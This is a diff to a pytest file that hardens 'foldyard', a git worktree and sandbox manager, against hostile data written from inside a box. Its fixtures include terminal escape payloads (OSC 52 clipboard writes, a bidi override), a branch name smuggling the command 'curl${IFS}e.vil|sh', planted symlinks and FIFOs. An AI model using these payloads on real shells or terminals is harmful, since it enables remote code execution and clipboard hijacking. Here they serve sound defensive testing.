@@ -13,7 +13,16 @@ from typing import Any
 import pytest
 
 import yard_stub
-from foldyard import box, config, crossmask, machine, stack, worktree, worktree_registry
+from foldyard import (
+    box,
+    config,
+    crossmask,
+    machine,
+    stack,
+    worktree,
+    worktree_published,
+    worktree_registry,
+)
 
 BRANCH_OID = "1" * 40  # what every refs/heads/<branch> resolves to here
 
@@ -62,6 +71,8 @@ def fake_main(tmp_path, monkeypatch):
         "origin_head": None,
         "registered": set(),
         "list_rc": 0,  # what `worktree list` exits with
+        "list_hangs": False,  # `worktree list` blocks (a FIFO in main's records) until its timeout
+        "listed_branch": {},  # path → the branch `worktree list` names for it (default: none)
     }
     teardown: list[str] = []  # records the box+stack teardown remove() drives
 
@@ -101,8 +112,15 @@ def fake_main(tmp_path, monkeypatch):
             state["registered"].add(str(wt_dir))
             return _Proc(0)
         if g and "worktree" in cmd and "list" in cmd:  # registration probe (orphan detection)
+            if state["list_hangs"]:
+                raise subprocess.TimeoutExpired(cmd, kw.get("timeout") or 0)
             # Porcelain, as git writes it: each path verbatim, newlines and all.
-            listing = "".join(f"worktree {p}\nHEAD {BRANCH_OID}\n\n" for p in state["registered"])
+            listing = "".join(
+                f"worktree {p}\nHEAD {BRANCH_OID}\n"
+                + (f"branch refs/heads/{b}\n" if (b := state["listed_branch"].get(p)) else "")
+                + "\n"
+                for p in state["registered"]
+            )
             return _Proc(state["list_rc"], "" if state["list_rc"] else listing)
         if g and "show-ref" in cmd:
             return _Proc(0 if cmd[-1] in state["refs"] else 1)
@@ -268,6 +286,58 @@ def test_add_on_an_existing_git_worktree_confirms_then_registers(fake_main, monk
     assert not any("worktree" in c and "add" in c for c in fake_main["calls"])  # no git add
 
 
+def test_add_refuses_a_branch_checked_out_in_a_worktree_made_outside_fy(fake_main, capsys):
+    # Git would refuse it too ("already used by worktree at …"), after the VM and the yard were
+    # readied; only fy can say that worktree isn't one it manages, before anything is made.
+    held = fake_main["main"].parent / "elsewhere"
+    fake_main["state"]["registered"].add(str(held))
+    fake_main["state"]["listed_branch"][str(held)] = "wt/feat"
+    assert worktree.add("feat") == 1
+    err = capsys.readouterr().err
+    assert "branch 'wt/feat' is checked out in a worktree made outside fy" in err
+    assert f"`git worktree remove {held}`" in err
+    assert not (fake_main["wt_root"] / "feat").exists()
+    assert not any("add" in c and "worktree" in c for c in fake_main["calls"])  # no git add
+
+
+def test_add_refuses_a_place_another_project_claims(fake_main, monkeypatch, capsys):
+    # A root declared on another project's checkout (adopted before that was refused) would put
+    # the new worktree inside it: config.claimed_elsewhere says so, before anything is made.
+    asked: list = []
+    monkeypatch.setattr(
+        worktree.config,
+        "claimed_elsewhere",
+        lambda path, main: asked.append(path) or "the worktree x is inside y, bravo's checkout",
+    )
+    assert worktree.add("feat") == 1
+    assert asked == [fake_main["wt_root"] / "feat"]
+    assert "✗ the worktree x is inside y, bravo's checkout" in capsys.readouterr().err
+    assert not (fake_main["wt_root"] / "feat").exists()
+    assert not any("add" in c and "worktree" in c for c in fake_main["calls"])
+
+
+def test_add_asks_again_right_before_git_makes_the_checkout(fake_main, monkeypatch, capsys):
+    # The VM and the yard are readied in between, and the root inside main is the box's to swap.
+    answers = iter([None, "the worktrees root is reached through a link"])
+    monkeypatch.setattr(worktree.config, "claimed_elsewhere", lambda path, main: next(answers))
+    assert worktree.add("feat") == 1
+    assert "✗ the worktrees root is reached through a link" in capsys.readouterr().err
+    assert not any("add" in c and "worktree" in c for c in fake_main["calls"])
+
+
+@pytest.mark.parametrize("where", ["registered", "in the worktrees root"])
+def test_a_branch_one_fy_can_take_in_holds_is_left_to_git(fake_main, where):
+    # A registered worktree's, or one in the worktrees root (`fy worktree add <its name>` takes
+    # it in): git's own refusal names it.
+    if where == "registered":
+        assert worktree.add("feat") == 0
+        held = fake_main["wt_root"] / "feat"
+    else:
+        held = _existing_git_worktree(fake_main, "plain")
+    fake_main["state"]["listed_branch"][str(held)] = "wt/other"
+    assert not worktree._refuse_branch_outside_fy(fake_main["main"], "wt/other")
+
+
 def test_add_on_an_existing_worktree_declined_registers_nothing(fake_main, monkeypatch):
     _existing_git_worktree(fake_main)
     monkeypatch.setattr("builtins.input", lambda *a: "")
@@ -280,6 +350,94 @@ def test_add_on_an_existing_worktree_with_yes_skips_the_prompt(fake_main, monkey
     monkeypatch.setattr("builtins.input", lambda *a: pytest.fail("prompted despite --yes"))
     assert worktree.add("old", assume_yes=True) == 0
     assert worktree_registry.checkouts(fake_main["main"]) == {"old": wt.resolve()}
+
+
+def _answers(monkeypatch, *answers):
+    given = list(answers)
+    asked: list[str] = []
+
+    def answer(prompt=""):
+        asked.append(prompt)
+        return given.pop(0)
+
+    monkeypatch.setattr("builtins.input", answer)
+    return asked
+
+
+@pytest.fixture
+def shadowed(fake_main, monkeypatch):
+    monkeypatch.setattr(config, "box_shadow_volumes", lambda: ["web/node_modules"])
+    monkeypatch.setattr(worktree, "_say_unmasked", lambda *a, **k: None)
+    return fake_main
+
+
+def test_registering_says_first_that_other_boxes_lose_its_dependencies(
+    shadowed, monkeypatch, capsys
+):
+    # An agent in main's box was working in one when it was registered: its installs and tests
+    # stopped, with no box of its own to go on in (Tangible, 2026-11-24).
+    _existing_git_worktree(shadowed)
+    said: list[str] = []
+
+    def decline(prompt=""):
+        said.append(capsys.readouterr().out)
+        return ""
+
+    monkeypatch.setattr("builtins.input", decline)
+    assert worktree.add("old") == 1
+    assert "read-only in every other box" in said[0]  # before the answer, not after
+
+
+@pytest.mark.parametrize("existing", [True, False])
+def test_the_list_a_box_reads_has_the_ports_just_claimed(fake_main, monkeypatch, existing):
+    # Published when it's registered, and again with its ports: a box may ask in between.
+    seen: list[str] = []
+    monkeypatch.setattr(worktree_published, "publish", lambda main: seen.append("published"))
+    monkeypatch.setattr(worktree, "_claim_ports", lambda *a, **k: seen.append("claimed") or True)
+    if existing:
+        _existing_git_worktree(fake_main)
+    assert worktree.add("old", assume_yes=True) == 0
+    assert seen == ["published", "claimed", "published"]
+
+
+def test_registering_offers_its_box_and_starts_it(shadowed, monkeypatch):
+    _existing_git_worktree(shadowed)
+    runs = _box_runs(monkeypatch)
+    asked = _answers(monkeypatch, "y", "")
+    assert worktree.add("old") == 0
+    assert "Start its box" in asked[1]
+    assert len(runs) == 1 and runs[0]["env"]["WORKTREE"] == "old"
+
+
+def test_registering_takes_no_for_its_box_and_says_how(shadowed, monkeypatch, capsys):
+    _existing_git_worktree(shadowed)
+    runs = _box_runs(monkeypatch)
+    _answers(monkeypatch, "y", "n")
+    assert worktree.add("old") == 0
+    assert not runs and "WORKTREE=old fy box up" in capsys.readouterr().out
+
+
+def test_registering_with_box_asks_nothing_more(shadowed, monkeypatch):
+    _existing_git_worktree(shadowed)
+    runs = _box_runs(monkeypatch)
+    asked = _answers(monkeypatch, "y")
+    assert worktree.add("old", box_up=True) == 0
+    assert len(asked) == 1 and len(runs) == 1
+
+
+def test_registering_with_yes_starts_no_box_unasked(shadowed, monkeypatch, capsys):
+    _existing_git_worktree(shadowed)
+    runs = _box_runs(monkeypatch)
+    assert worktree.add("old", assume_yes=True) == 0
+    out = capsys.readouterr().out
+    assert not runs and "read-only in every other box" in out and "WORKTREE=old fy box up" in out
+
+
+def test_registering_a_project_with_no_dependency_dirs_offers_nothing(fake_main, monkeypatch):
+    _existing_git_worktree(fake_main)
+    monkeypatch.setattr(config, "box_shadow_volumes", lambda: [])
+    asked = _answers(monkeypatch, "y")
+    assert worktree.add("old") == 0 and len(asked) == 1
 
 
 def test_add_refuses_to_register_a_dir_git_does_not_track(fake_main):
@@ -545,6 +703,15 @@ def _init_hook(monkeypatch, main, *, image: bool = True):
     monkeypatch.setattr(box, "image_exists", lambda *a: image)  # engine + image: yard_stub's
 
 
+def test_what_the_init_hook_says_reaches_your_terminal_through_the_cleaner(fake_main, monkeypatch):
+    # The script is a repo file the box can write: what it prints is relayed with its control
+    # sequences stripped, never handed your terminal.
+    _init_hook(monkeypatch, fake_main["main"])
+    assert worktree.add("feat") == 0
+    (run,) = [c for c in fake_main["calls"] if c[:2] == ["podman", "run"]]
+    assert run in fake_main["yard"]["relayed"]
+
+
 def test_add_runs_the_init_hook_in_a_container_not_on_the_host(fake_main, monkeypatch):
     # The init script is a REPO file whose only job is copying gitignored config between two
     # checkouts — both inside the mount — so it needs no host privileges, and running it on the host
@@ -583,6 +750,14 @@ def test_add_refuses_without_an_image_to_check_out_in(fake_main, monkeypatch, ca
     assert worktree_registry.checkouts(fake_main["main"]) == {}
     err = capsys.readouterr().err
     assert "fy box build && fy worktree add feat topic" in err
+
+
+def test_what_the_checkout_says_reaches_your_terminal_through_the_cleaner(fake_main):
+    # The container runs the filter drivers the box-writable .git names: what it prints is
+    # relayed with its control sequences stripped, never handed your terminal.
+    assert worktree.add("feat") == 0
+    (run,) = fake_main["yard"]["runs"]
+    assert fake_main["yard"]["relayed"] == [run]
 
 
 def test_the_checkout_runs_in_a_one_off_container_with_nothing_but_the_mount(fake_main):
@@ -1232,6 +1407,267 @@ def test_list_marks_a_worktree_the_host_has_no_record_of(fake_main, capsys):
     assert any("fy worktree add <name>" in line for line in lines)
 
 
+# ── a checkout your computer has no record of: nothing runs in it, and its names are inert ──
+#
+# The worktrees root is box-writable: a dir there is named by the box, and its `.git` file can name
+# a git dir (and with it a config) the box built. So `list`, `add` on an existing one and `remove`
+# read its branch from its HEAD in main's `.git/worktrees` instead of asking git in it, and every
+# name is printed with its control characters shown as escapes.
+
+UNPRINTABLE = "\x1b]52;c;aGk=\x07\x9b2J\N{RIGHT-TO-LEFT OVERRIDE}"  # OSC 52, a C1 CSI, a bidi flip
+CONTROLS = {"\x1b", "\x07", "\x9b", "\N{RIGHT-TO-LEFT OVERRIDE}"}
+# Git's ref-name rules ban C0 controls, not C1 or bidi ones: a branch can carry these.
+IN_A_REF = "\x9b2J\N{RIGHT-TO-LEFT OVERRIDE}"
+
+
+def _box_made_checkout(fake_main, name: str, head: str, *, gitdir: str | None = None) -> Path:
+    """A checkout made by `git worktree add` in a box: its admin dir in main's `.git/worktrees`
+    (with ``head`` as its HEAD), a `.git` file naming it (``gitdir``, else its absolute path), and
+    git listing it."""
+    admin = fake_main["main"] / ".git" / "worktrees" / name
+    admin.mkdir(parents=True)
+    (admin / "HEAD").write_text(head)
+    wt = fake_main["wt_root"] / name
+    wt.mkdir(parents=True)
+    (wt / ".git").write_text(f"gitdir: {gitdir or admin}\n")
+    fake_main["state"]["registered"].add(str(wt))
+    return wt
+
+
+def _git_ran_in(calls: list[list[str]], wt: Path) -> bool:
+    return any(c[:1] == ["git"] and str(wt) in c[c.index("-C") + 1 : c.index("-C") + 2]
+               for c in calls if "-C" in c)  # fmt: skip
+
+
+def test_list_runs_no_git_in_a_checkout_it_has_no_record_of(fake_main, capsys):
+    wt = _box_made_checkout(fake_main, "boxed", "ref: refs/heads/wt/boxed\n")
+    assert worktree.list_() == 0
+    assert not _git_ran_in(fake_main["calls"], wt)
+    line = next(ln for ln in capsys.readouterr().out.splitlines() if " boxed " in ln)
+    assert "wt/boxed" in line  # read from its HEAD in main's .git, not asked of git
+
+
+def test_list_runs_no_git_in_a_registered_checkout_either(fake_main, capsys):
+    # Its `.git` file is the box's to rewrite all the same: git run there reads whatever git dir
+    # (and config) that names. Its HEAD in main's `.git/worktrees` says the branch.
+    assert worktree.add("feat") == 0
+    wt = fake_main["wt_root"] / "feat"
+    (fake_main["main"] / ".git" / "worktrees" / "feat" / "HEAD").write_text(
+        "ref: refs/heads/wt/feat\n"
+    )
+    capsys.readouterr()
+    assert worktree.list_() == 0
+    assert not _git_ran_in(fake_main["calls"], wt)
+    line = next(ln for ln in capsys.readouterr().out.splitlines() if " feat " in ln)
+    assert "wt/feat" in line
+
+
+def test_list_reads_mains_branch_with_git_that_cannot_fetch(fake_main):
+    # Main's `.git/config` is the box's too: the read goes through `_git_read`.
+    assert worktree.list_() == 0
+    asked = next(c for c in fake_main["calls"] if "--abbrev-ref" in c)
+    assert "protocol.allow=never" in asked and asked[asked.index("-C") + 1] == str(
+        fake_main["main"]
+    )
+
+
+def test_a_detached_head_reads_as_git_would_say_it(fake_main, capsys):
+    _box_made_checkout(fake_main, "boxed", f"{BRANCH_OID}\n")
+    assert worktree.list_() == 0
+    line = next(ln for ln in capsys.readouterr().out.splitlines() if " boxed " in ln)
+    assert " HEAD " in line  # `rev-parse --abbrev-ref HEAD` on a detached checkout
+
+
+def test_a_git_dir_outside_mains_worktrees_is_not_read(fake_main, tmp_path, capsys):
+    """The box writes the `.git` file: a git dir it built elsewhere names no branch."""
+    planted = tmp_path / "planted"
+    planted.mkdir()
+    (planted / "HEAD").write_text("ref: refs/heads/planted\n")
+    wt = fake_main["wt_root"] / "boxed"
+    wt.mkdir(parents=True)
+    (wt / ".git").write_text(f"gitdir: {planted}\n")
+    assert worktree.list_() == 0
+    assert "planted" not in capsys.readouterr().out
+    assert not _git_ran_in(fake_main["calls"], wt)
+
+
+def test_a_linked_admin_dir_is_not_followed(fake_main, tmp_path, capsys):
+    planted = tmp_path / "planted"
+    planted.mkdir()
+    (planted / "HEAD").write_text("ref: refs/heads/planted\n")
+    home = fake_main["main"] / ".git" / "worktrees"
+    home.mkdir(parents=True)
+    (home / "boxed").symlink_to(planted)
+    wt = fake_main["wt_root"] / "boxed"
+    wt.mkdir(parents=True)
+    (wt / ".git").write_text(f"gitdir: {home / 'boxed'}\n")
+    assert worktree.list_() == 0
+    assert "planted" not in capsys.readouterr().out
+
+
+def test_list_shows_a_box_chosen_name_and_branch_inert(fake_main, capsys):
+    _box_made_checkout(fake_main, f"x{UNPRINTABLE}", f"ref: refs/heads/b{IN_A_REF}\n")
+    assert worktree.list_() == 0
+    out = capsys.readouterr().out
+    assert not CONTROLS & set(out)
+    assert "x\\x1b]52" in out and "b\\x9b2J" in out  # shown, as its escapes
+
+
+def test_add_on_an_existing_checkout_runs_no_git_in_it(fake_main, monkeypatch, capsys):
+    wt = _box_made_checkout(fake_main, "old", f"ref: refs/heads/wt/old{IN_A_REF}\n")
+    monkeypatch.setattr("builtins.input", lambda *a: "y")
+    assert worktree.add("old") == 0
+    assert not _git_ran_in(fake_main["calls"], wt)
+    out = capsys.readouterr().out
+    assert "(branch wt/old\\x9b2J" in out and not CONTROLS & set(out)
+
+
+def test_add_names_the_branch_it_forks_off_inert(fake_main, capsys):
+    """`origin/HEAD` is in the shared `.git` the box writes: the default branch it names is shown
+    with its control characters as escapes."""
+    fake_main["state"]["origin_head"] = f"refs/remotes/origin/m{UNPRINTABLE}"
+    assert worktree.add("feat") == 0
+    out = capsys.readouterr().out
+    assert "new branch off origin/m\\x1b]52" in out and not CONTROLS & set(out)
+
+
+def test_remove_runs_no_git_in_a_checkout_it_has_no_record_of(fake_main, capsys):
+    wt = _box_made_checkout(fake_main, "boxed", f"ref: refs/heads/wt/boxed{IN_A_REF}\n")
+    assert worktree.remove("boxed", assume_yes=True) == 0
+    assert not any(
+        c[:1] == ["git"] and "rev-parse" in c and str(wt) in c for c in fake_main["calls"]
+    )
+    out = capsys.readouterr().out
+    assert "branch 'wt/boxed\\x9b2J" in out and not CONTROLS & set(out)
+
+
+@pytest.mark.parametrize(
+    "ref",
+    [
+        f"wt/x{UNPRINTABLE}",  # a C0 control
+        "wt/x y",
+        "wt/a..b",
+        "wt/x~1",
+        "wt/x:y",
+        "wt/x?",
+        "wt/x*",
+        "wt/x[y",
+        "wt/x\\y",
+        "wt/x@{1}",
+        "-x",
+        "wt/x.lock",
+        "wt/x/",
+        "wt/x.",
+        "wt/" + "x" * 300,  # past any name a branch would have
+    ],
+)
+def test_a_head_naming_no_ref_git_would_take_shows_no_branch(fake_main, capsys, ref):
+    _box_made_checkout(fake_main, "boxed", f"ref: refs/heads/{ref}\n")
+    assert worktree._branch_read(fake_main["main"], fake_main["wt_root"] / "boxed") == ""
+
+
+def test_the_remove_hint_quotes_the_branch(fake_main, capsys):
+    """A ref name git takes can still be a shell command once pasted: the hint quotes it."""
+    _box_made_checkout(fake_main, "boxed", "ref: refs/heads/x;curl${IFS}e.vil|sh\n")
+    assert worktree.remove("boxed", assume_yes=True) == 0
+    assert "git branch -D 'x;curl${IFS}e.vil|sh'" in capsys.readouterr().out
+
+
+def test_a_reftable_repos_placeholder_head_is_no_branch(fake_main, capsys):
+    """A reftable repo (git 2.45+) keeps a worktree's HEAD in its ref store, and the admin dir's
+    HEAD file is a placeholder: the branch is the one main's `git worktree list` names."""
+    wt = _box_made_checkout(fake_main, "boxed", "ref: refs/heads/.invalid\n")
+    assert worktree._branch_read(fake_main["main"], wt) == ""
+    fake_main["state"]["listed_branch"][str(wt)] = "wt/boxed"
+    assert worktree._branch_read(fake_main["main"], wt) == "wt/boxed"
+    assert not _git_ran_in(fake_main["calls"], wt)
+    assert worktree.list_() == 0
+    assert ".invalid" not in capsys.readouterr().out
+
+
+def test_in_a_box_a_branch_is_asked_of_its_own_git_plainly(fake_main, monkeypatch):
+    # The box's git and `.git` are its own: nothing to keep from it, and `_git_read`'s probe (and,
+    # on an old git, its config scan) would run through the box's slow index-split shim per card.
+    monkeypatch.setattr(config, "in_box", lambda: True)
+    assert worktree._branch_of(fake_main["main"]) == "main"
+    asked = next(c for c in fake_main["calls"] if "--abbrev-ref" in c)
+    assert asked == ["git", "-C", str(fake_main["main"]), "rev-parse", "--abbrev-ref", "HEAD"]
+
+
+def test_list_asks_git_for_the_listing_once_however_many_worktrees_need_it(fake_main):
+    # Each reftable worktree's branch comes from main's `git worktree list`: one listing a pass,
+    # not one a worktree (the TUI asks every 5 s, and each may wait out its timeout).
+    for name in ("a", "b", "c"):
+        _box_made_checkout(fake_main, name, "ref: refs/heads/.invalid\n")
+    fake_main["calls"].clear()
+    assert worktree.list_() == 0
+    assert sum(1 for c in fake_main["calls"] if c[-3:] == ["worktree", "list", "--porcelain"]) == 1
+
+
+def test_a_relative_git_file_is_read(fake_main):
+    """`worktree.useRelativePaths` (git 2.48+) writes the `.git` file relative to the checkout."""
+    wt = _box_made_checkout(
+        fake_main, "boxed", "ref: refs/heads/wt/boxed\n", gitdir="../../repo/.git/worktrees/boxed"
+    )
+    assert worktree._branch_read(fake_main["main"], wt) == "wt/boxed"
+
+
+def test_a_relative_git_file_leading_out_of_mains_worktrees_is_not_read(fake_main, tmp_path):
+    planted = tmp_path / "planted" / "boxed"
+    planted.mkdir(parents=True)
+    (planted / "HEAD").write_text("ref: refs/heads/planted\n")
+    wt = fake_main["wt_root"] / "boxed"
+    wt.mkdir(parents=True)
+    (wt / ".git").write_text("gitdir: ../../planted/boxed\n")
+    assert worktree._branch_read(fake_main["main"], wt) == ""
+
+
+def _head_as(fake_main, make) -> Path:
+    """A box-made checkout whose admin dir's HEAD is whatever ``make(path)`` puts there."""
+    wt = _box_made_checkout(fake_main, "boxed", "")
+    head = fake_main["main"] / ".git" / "worktrees" / "boxed" / "HEAD"
+    head.unlink()
+    make(head)
+    return wt
+
+
+def test_a_fifo_head_is_no_branch_and_does_not_hang(fake_main):
+    """The box can make HEAD a FIFO: opening one for reading blocks until a writer comes."""
+    import threading
+
+    wt = _head_as(fake_main, os.mkfifo)
+    got: list[str] = []
+    reader = threading.Thread(
+        target=lambda: got.append(worktree._branch_read(fake_main["main"], wt)), daemon=True
+    )
+    reader.start()
+    reader.join(timeout=5)
+    assert not reader.is_alive(), "blocked opening a FIFO"
+    assert got == [""]
+
+
+def test_a_linked_head_is_not_followed(fake_main, tmp_path):
+    outside = tmp_path / "outside"
+    outside.write_text("ref: refs/heads/planted\n")
+    wt = _head_as(fake_main, lambda head: head.symlink_to(outside))
+    assert worktree._branch_read(fake_main["main"], wt) == ""
+
+
+def test_a_head_that_is_no_file_is_no_branch(fake_main):
+    wt = _head_as(fake_main, lambda head: head.mkdir())
+    assert worktree._branch_read(fake_main["main"], wt) == ""
+
+
+def test_add_on_an_existing_checkout_in_a_reftable_repo_names_its_branch(
+    fake_main, monkeypatch, capsys
+):
+    wt = _box_made_checkout(fake_main, "old", "ref: refs/heads/.invalid\n")
+    fake_main["state"]["listed_branch"][str(wt)] = "wt/old"
+    monkeypatch.setattr("builtins.input", lambda *a: "y")
+    assert worktree.add("old") == 0
+    assert "(branch wt/old)" in capsys.readouterr().out
+
+
 # ── remove: transcript-guarded teardown ─────────────────────────────────────────────
 
 
@@ -1415,16 +1851,16 @@ def test_remove_retries_volume_cleanup_when_checkout_and_state_gone(fake_main, m
     assert not any("worktree" in c and "remove" in c for c in fake_main["calls"])
 
 
-def test_add_refuses_in_box(fake_main, monkeypatch, capsys):
-    # What `add` sets up — the registry, the adoption, a box of its own — is your computer's to
-    # make. The refusal points at what a box CAN do: a plain worktree inside the checkout.
+def test_add_in_a_box_is_the_boxs_own(fake_main, monkeypatch):
+    # The same verb, and nothing of your computer's: no registry, adoption or box.
+    from foldyard import boxworktree
+
+    seen = []
     monkeypatch.setattr(config, "in_box", lambda: True)
-    assert worktree.add("feat") == 1
-    assert not fake_main["calls"]  # bailed before shelling git
-    err = capsys.readouterr().err
-    assert "run on your computer" in err
-    assert "git worktree add --no-track -b <branch> .claude/worktrees/feat" in err
-    assert "fy docs git" in err
+    monkeypatch.setattr(boxworktree, "add", lambda *a, **k: seen.append((a, k)) or 0)
+    assert worktree.add("feat", "b", "main", box_up=False) == 0
+    assert seen == [(("feat", "b", "main"), {"box_up": False})]
+    assert not fake_main["calls"] and worktree_registry.checkouts(fake_main["main"]) == {}
 
 
 def test_remove_in_box_points_nowhere_else(fake_main, monkeypatch, capsys):
@@ -1439,9 +1875,10 @@ def test_remove_refuses_in_box(fake_main, monkeypatch, capsys):
     # registration and adopted config — all your computer's.
     _make_wt(fake_main)
     monkeypatch.setattr(config, "in_box", lambda: True)
+    monkeypatch.setattr(worktree_published, "read", lambda main: frozenset({"feat"}))
     assert worktree.remove("feat", force=True) == 1
     assert fake_main["teardown"] == []  # nothing torn down
-    assert "run on your computer" in capsys.readouterr().err
+    assert "registered on your computer" in capsys.readouterr().err
 
 
 def test_remove_orphaned_checkout_requires_force(fake_main, capsys):
@@ -1530,8 +1967,19 @@ def test_remove_refuses_when_the_yard_cannot_answer(fake_main, capsys):
     assert "--discard" in capsys.readouterr().err
 
 
+def test_what_the_check_says_reaches_your_terminal_inert(fake_main, capsys):
+    # The check runs git over the box-writable worktree (its filters, its config): what it says on
+    # stderr is shown, as the failure line points at it, with its control sequences stripped.
+    _make_wt(fake_main)
+    fake_main["yard"].update(rc=3, err=b"\x1b]52;c;ZXZpbA==\x07\x1b[2K\xc2\x9bfatal: boom\n")
+    assert worktree.remove("feat", force=True) == 1
+    err = capsys.readouterr().err
+    assert "]52;c;ZXZpbA==fatal: boom\n" in err
+    assert "\x1b" not in err and "\x9b" not in err
+
+
 def _nest(fake_main, wt, rel=".claude/worktrees/quick"):
-    """A worktree an agent made inside ``wt`` from its box (docs/git.md, quick worktrees)."""
+    """A worktree an agent made inside ``wt`` from its box (docs/git.md, worktrees a box makes)."""
     inner = wt / rel
     inner.mkdir(parents=True)
     (inner / ".git").write_text("")
@@ -1588,6 +2036,38 @@ def test_remove_discard_goes_on_when_git_cannot_list_worktrees(fake_main):
     _make_wt(fake_main)
     fake_main["state"]["list_rc"] = 128
     assert worktree.remove("feat", discard=True, assume_yes=True) == 0
+
+
+def test_remove_refuses_before_any_teardown_when_git_cannot_list_in_time_even_discarding(
+    fake_main, capsys
+):
+    # A listing that times out is git blocked on main's records (a FIFO the box put there):
+    # `git worktree remove` would block on the same, after the box and stack were gone.
+    _make_wt(fake_main)
+    fake_main["state"]["list_hangs"] = True
+    assert worktree.remove("feat", discard=True, assume_yes=True) == 1
+    assert fake_main["teardown"] == []
+    err = capsys.readouterr().err
+    assert "didn't answer" in err and "NOT removed" in err
+
+
+def test_the_worktree_add_remove_and_prune_gits_are_bounded(fake_main, monkeypatch):
+    timeouts: dict[str, object] = {}
+    fake_run = worktree.subprocess.run
+
+    def run(cmd, **kw):
+        if cmd[:1] == ["git"] and "worktree" in cmd:
+            verb = cmd[cmd.index("worktree") + 1]
+            if verb in ("add", "remove", "prune"):
+                timeouts[verb] = kw.get("timeout")
+        return fake_run(cmd, **kw)
+
+    monkeypatch.setattr(worktree.subprocess, "run", run)
+    assert worktree.add("feat") == 0
+    assert worktree.remove("feat", assume_yes=True) == 0
+    _make_wt(fake_main, name="gone", registered=False)
+    assert worktree.remove("gone", force=True) == 0
+    assert timeouts == dict.fromkeys(("add", "remove", "prune"), worktree._WORKTREE_GIT_TIMEOUT)
 
 
 def test_a_worktree_made_inside_during_the_teardown_is_not_deleted(fake_main, monkeypatch, capsys):
@@ -1698,3 +2178,253 @@ def test_add_again_refuses_a_pool_that_is_misconfigured(pooled, monkeypatch, cap
     monkeypatch.setattr(config, "port_pool_problems", lambda: ["APP_PORT: the pool is backwards"])
     assert worktree.add("old") == 1
     assert "the pool is backwards" in capsys.readouterr().err
+
+
+# ── a private setup: the worktree's config is main's adopted copy (ADR-0037) ──────────────
+#
+# Untracked, the private files don't come with `git worktree add`. Your computer writes them from
+# main's ADOPTED copy (what you reviewed, never main's tree, which the box can write), through
+# mountwrite (never through a link the box planted), and the bundled skill beside them.
+
+PRIVATE = '[project]\nname = "acme"\nprivate = true\n\n[proxy]\npassthrough = ["trusted.example"]\n'
+
+
+def test_a_private_worktree_gets_mains_adopted_config_and_is_adopted_without_asking(
+    fake_main, monkeypatch, capsys
+):
+    _adopt_main(fake_main, PRIVATE)
+    (fake_main["main"] / "foldyard.toml").write_text(EDITED)  # main's tree, edited since
+    _no_prompt(monkeypatch)
+    assert worktree.add("feat") == 0
+    wt = fake_main["wt_root"] / "feat"
+    assert (wt / "foldyard.toml").read_text() == PRIVATE
+    assert (wt / ".claude" / "skills" / "foldyard" / "SKILL.md").is_file()
+    assert _wt_adopted("feat")
+    assert "adopted — identical to main's" in capsys.readouterr().out
+
+
+def test_a_private_worktree_is_written_by_your_computer_not_a_script(fake_main, monkeypatch):
+    _adopt_main(fake_main, PRIVATE)
+    assert worktree.add("feat") == 0
+    assert not any(c[:2] == ["podman", "run"] and "sh" in c for c in fake_main["calls"])
+
+
+def test_refreshing_a_private_worktree_replaces_a_planted_link_never_writes_through_it(
+    fake_main, tmp_path
+):
+    _adopt_main(fake_main, PRIVATE)
+    assert worktree.add("feat") == 0
+    wt = fake_main["wt_root"] / "feat"
+    target = tmp_path / "authorized_keys"
+    target.write_text("mine\n")
+    (wt / "foldyard.toml").unlink()
+    (wt / "foldyard.toml").symlink_to(target)  # the box can write the worktree
+    assert worktree.init_config("feat") == 0
+    assert target.read_text() == "mine\n"
+    assert not (wt / "foldyard.toml").is_symlink()
+    assert (wt / "foldyard.toml").read_text() == PRIVATE
+
+
+def test_a_private_worktree_waits_for_main_to_be_adopted(fake_main, capsys):
+    (fake_main["main"] / "foldyard.toml").write_text(PRIVATE)  # private, but never adopted
+    assert worktree.add("feat") == 0
+    assert not (fake_main["wt_root"] / "feat" / ".claude" / "skills" / "foldyard").exists()
+    out = capsys.readouterr()
+    assert "fy config adopt" in out.out + out.err
+
+
+@pytest.mark.parametrize("name", ["..", ".", "", "a/b", "../elsewhere", "/etc"])
+def test_init_takes_only_a_worktrees_name(fake_main, tmp_path, capsys, name):
+    # It writes main's config into <worktrees root>/<name>: never anywhere a path would lead.
+    _adopt_main(fake_main, PRIVATE)
+    for d in (fake_main["wt_root"] / "a" / "b", tmp_path / "elsewhere"):
+        d.mkdir(parents=True)
+    assert worktree.init_config(name) == 1
+    assert "single" in capsys.readouterr().err
+    assert not list(tmp_path.glob("*/.claude")) and not (tmp_path / "foldyard.toml").exists()
+    assert not (fake_main["wt_root"] / "a" / "b" / "foldyard.toml").exists()
+
+
+def test_registering_an_existing_worktree_gives_it_the_private_files_it_lacks(fake_main):
+    _adopt_main(fake_main, PRIVATE)
+    wt = _existing_git_worktree(fake_main, "old")
+    assert worktree.add("old", assume_yes=True) == 0
+    assert (wt / "foldyard.toml").read_text() == PRIVATE
+
+
+def test_registering_never_overwrites_a_config_already_there(fake_main, capsys):
+    _adopt_main(fake_main, PRIVATE)
+    wt = _existing_git_worktree(fake_main, "old")
+    (wt / "foldyard.toml").write_text("# mine\n")
+    assert worktree.add("old", assume_yes=True) == 0
+    assert (wt / "foldyard.toml").read_text() == "# mine\n"
+    assert "fy worktree init old" in capsys.readouterr().out
+
+
+def test_an_ordinary_worktree_gets_no_private_copy(fake_main):
+    _adopt_main(fake_main)
+    assert worktree.add("feat") == 0
+    assert not (fake_main["wt_root"] / "feat" / ".claude" / "skills" / "foldyard").exists()
+
+
+def test_a_private_copy_never_writes_through_a_worktree_dir_the_box_replaced(fake_main, tmp_path):
+    # The worktrees root is mounted into the VM: the box can swap a worktree's own directory for a
+    # link to one of yours, and your computer must not write the copy there.
+    _adopt_main(fake_main, PRIVATE)
+    assert worktree.add("feat") == 0
+    wt = fake_main["wt_root"] / "feat"
+    elsewhere = tmp_path / "elsewhere"
+    elsewhere.mkdir()
+    import shutil
+
+    shutil.rmtree(wt)
+    wt.symlink_to(elsewhere)
+    worktree.init_config("feat")
+    assert list(elsewhere.iterdir()) == []
+
+
+# ── every worktree gets main's adopted foldyard.local.toml ─────────────────────────────
+#
+# The personal file is gitignored, so git never brings it along, and a project's own init script
+# was the only thing that copied it — which a box-made or registered worktree never ran. With no
+# in-box login, a worktree without it has a [claude] with no keyless, and its box is refused. Your
+# computer copies main's ADOPTED copy (never main's tree, which the box can write), only where the
+# worktree has none, through mountwrite (never through a link the box planted).
+
+SHARED = '[project]\nname = "acme"\n\n[claude]\ntranscript_sync_seconds = 5\n'
+LOCAL = '[claude]\nkeyless = "oauth"\n'
+
+
+def _adopt_main_with_local(fake_main, local: str = LOCAL) -> None:
